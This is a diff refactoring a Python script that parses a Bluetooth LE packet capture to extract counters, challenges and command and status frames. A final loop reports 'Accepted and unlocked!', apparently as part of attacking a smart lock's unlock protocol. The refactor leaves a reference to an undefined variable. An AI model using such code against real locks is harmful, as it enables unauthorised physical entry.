@@ -11,60 +11,64 @@ def xor_bytes(b1: bytes, b2: bytes) -> bytes:
 
 pcap = rdpcap("capture-5.pcap")
 
-group_by_connections = defaultdict(list)
-connections_idx = []
+def get_grouped_connections(pcap):
+    
+    group_by_acc_addr = defaultdict(list)
 
-for idx, pkt in enumerate(pcap):
-    if not pkt.haslayer(BTLE):
-        continue
-    
-    acc_addr = pkt[BTLE].access_addr
-    
-    if acc_addr != 0x8e89bed6 and pkt.haslayer(ATT_Hdr):
-        group_by_connections[acc_addr].append(idx)
-        connections_idx.append(idx)
+    for idx, pkt in enumerate(pcap):
+        if not pkt.haslayer(BTLE):
+            continue
         
-
-sessions = []    
-    
-for acc_addr in group_by_connections:
-    print(f"\nConnections with AA {hex(acc_addr)}: {group_by_connections[acc_addr]}\n")
-    
-    counter = None
-    challenge = None
-    cmd_frame = None
-    status_frame = None
-    cmd_handle = None
-    
-    for idx in group_by_connections[acc_addr]:
-        pkt = pcap[idx]
+        acc_addr = pkt[BTLE].access_addr
         
-        opcode = pkt[ATT_Hdr].opcode
-        payload = bytes(pkt[ATT_Hdr].payload)
-        
-        if(
-            opcode == 0x0b
-        ):
-            counter = int.from_bytes(payload, "little")
-        elif(
-            opcode == 0x1b
-            and len(payload[2:]) == 4
-        ):
-            challenge = payload[2:]
-        elif(
-            (opcode == 0x12
-            or opcode == 0x52)
-            and len(payload[2:]) == 11
-        ):
-            cmd_handle = int.from_bytes(payload[:2], "little")
-            cmd_frame = payload[2:]
-        elif(
-            opcode == 0x1b
-            and len(payload[2:]) == 11
-        ):
-            status_frame = payload[2:]
+        if acc_addr != 0x8e89bed6 and pkt.haslayer(ATT_Hdr):
+            group_by_acc_addr[acc_addr].append(idx)
             
-    sessions.append((counter, challenge, cmd_frame, status_frame, cmd_handle))
+    return group_by_acc_addr
+        
+def get_sessions_parameters(pcap, connections):
+    
+    sessions = []    
+        
+    for acc_addr in connections:
+        
+        counter = None
+        challenge = None
+        cmd_frame = None
+        status_frame = None
+        cmd_handle = None
+        
+        for idx in connections[acc_addr]:
+            pkt = pcap[idx]
+            
+            opcode = pkt[ATT_Hdr].opcode
+            payload = bytes(pkt[ATT_Hdr].payload)
+            
+            if(
+                opcode == 0x0b
+            ):
+                counter = int.from_bytes(payload, "little")
+            elif(
+                opcode == 0x1b
+                and len(payload[2:]) == 4
+            ):
+                challenge = payload[2:]
+            elif(
+                (opcode == 0x12
+                or opcode == 0x52)
+                and len(payload[2:]) == 11
+            ):
+                cmd_handle = int.from_bytes(payload[:2], "little")
+                cmd_frame = payload[2:]
+            elif(
+                opcode == 0x1b
+                and len(payload[2:]) == 11
+            ):
+                status_frame = payload[2:]
+                
+        sessions.append((counter, challenge, cmd_frame, status_frame, cmd_handle))
+        
+    return sessions
     
 print(len(sessions))
 
@@ -181,4 +185,5 @@ while True:
         accept_check = xor_bytes(status_frame, key)[0]
         if accept_check == 0:
             print("Accepted and unlocked!")
-        
+            
+# TO-DO REFACTOR!
